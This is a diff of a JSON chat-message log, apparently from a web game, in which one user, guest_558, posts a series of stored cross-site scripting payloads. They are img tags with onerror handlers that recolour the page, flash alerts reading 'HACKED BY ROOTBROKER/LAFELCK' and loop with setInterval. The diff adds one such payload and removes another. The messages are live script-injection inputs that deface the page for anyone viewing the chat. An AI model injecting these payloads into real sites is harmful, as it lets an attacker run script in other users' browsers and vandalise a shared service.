@@ -4,6 +4,11 @@
   "messages": [
     {
       "user": "guest_558",
+      "text": "<img src=x onerror=\"document.bgColor='blue'\">",
+      "time": 1797729085418
+    },
+    {
+      "user": "guest_558",
       "text": "<img src=x onerror='setInterval(\"alert(`HACKED BY ROOTBROKER/LAFELCK`)\",1000)'>",
       "time": 1797728990487
     },
@@ -21,11 +26,6 @@
       "user": "guest_558",
       "text": "<img src=x onerror=\"setInterval('document.body.style.background=red',50)\">",
       "time": 1797728815113
-    },
-    {
-      "user": "guest_558",
-      "text": "<img src=x onerror=\"setInterval('alert(1)',1000)\">",
-      "time": 1797728713921
     }
   ],
   "lastGame": {
